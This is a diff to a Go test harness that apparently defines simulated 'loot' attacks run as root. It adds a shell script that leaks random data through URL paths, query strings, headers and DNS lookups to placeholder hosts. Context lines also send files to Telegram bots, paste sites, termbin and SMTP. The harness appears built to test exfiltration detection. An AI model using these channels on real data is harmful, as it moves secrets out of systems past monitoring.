@@ -37,6 +37,14 @@ curl -s $F -F f=@/tmp/r https://api.telegram.org/bot$B/sendDocument?chat_id=5; c
 curl -s -d chat_id=@$RANDOM --data-urlencode text@/tmp/q https://api.telegram.org/bot$B/sendMessage; curl -s --data-binary @/tmp/q https://paste.rs; nc -q 0 termbin.com 9999 < /tmp/q
 curl -s smtps://smtp.gmail.com --mail-from a@example.com --mail-rcpt b@example.com -u a:b -T /tmp/q; nslookup $RANDOM.$RANDOM.x.oast.fun; curl -s -d @/tmp/q https://x.trycloudflare.com/ & done > /dev/null 2>&1) & done; wait`
 
+// toldInAddresses is all that is looked for in an address and a head: long ones with many pieces, each of which is read as
+// several wrappings, and names that nobody has.
+const toldInAddresses = `u=$(head -c 60000 /dev/urandom | base64 -w0 | tr +/ -_); p=$(echo $u | cut -c1-60000 | sed 's/.\{22\}/&\//g'); q=$(echo $u | cut -c1-60000 | sed 's/.\{22\}/&\&k=/g')
+H=$(for i in $(seq 1 60); do printf -- '-H X-%d:%s ' $i $(echo $u | cut -c$((i*900))-$((i*900+890))); done)
+for i in $(seq 1 20); do (while :; do r=$RANDOM
+curl -s -m 1 $H "http://192.0.2.50/$p"; curl -s -m 1 "http://x.trycloudflare.com/a.sh?k=$q"; curl -s "http://webhook.site/11111111-2222-4333-8444-555555555555/$p?$q"; curl -s "https://x.trycloudflare.com/a$RANDOM.sh?k=$(echo $u | cut -c$((r+1))-$((r+24)))"
+nslookup $(echo $u | cut -c$((r+1))-$((r+60))).$RANDOM.example.com; nslookup $RANDOM.oast.fun; done > /dev/null 2>&1) & done; wait`
+
 // attacks are named after what they are; those that begin with "small" run with small limits for logs and samples.
 func attacks() []attack {
 	return []attack{
@@ -109,6 +117,7 @@ for i in range(100000):
 
 		{name: "loot", do: lines(1, 60, 2, "root", sentAway), take: 40 * time.Second},
 		{name: "loot-many", do: lines(100, 1, 2, "root", sentAway), take: 40 * time.Second},
+		{name: "loot-addresses", do: lines(1, 60, 2, "root", toldInAddresses), take: 40 * time.Second},
 		{name: "loot-mail", do: lines(1, 60, 2, "root", `python3 -c "
 import socket, threading
 def f():
